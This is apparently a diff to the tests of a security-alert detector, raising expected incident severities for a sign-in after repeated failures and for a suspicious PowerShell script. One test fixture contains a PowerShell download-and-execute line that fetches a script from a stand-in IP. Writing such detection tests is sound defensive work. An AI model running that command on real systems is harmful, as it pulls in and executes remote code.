@@ -56,7 +56,7 @@ def of(rule_id: str, events):
 
 def test_a_sign_in_after_repeated_failures_is_one_high_incident():
     [incident] = of(SUCCESS_RULE, [*failures(5), signed_in(6, 60)])
-    assert incident.severity == "error"
+    assert incident.severity == "critical"
     assert incident.category == "authentication"
     assert incident.title == "Successful sign-in after repeated failures: alice"
     assert incident.evidence_event_ids == ["1", "2", "3", "4", "5", "6"]
@@ -183,7 +183,7 @@ def test_script_blocks_with_known_attack_techniques_are_reported_with_the_reason
         "windows.powershell.suspicious-script",
         [script(1, "IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.1/a.ps1')")],
     )
-    assert incident.severity == "warning"
+    assert incident.severity == "error"
     assert "downloads" in incident.reasons[0]
     assert "192.0.2.1" not in " ".join([incident.title, *incident.reasons])
 
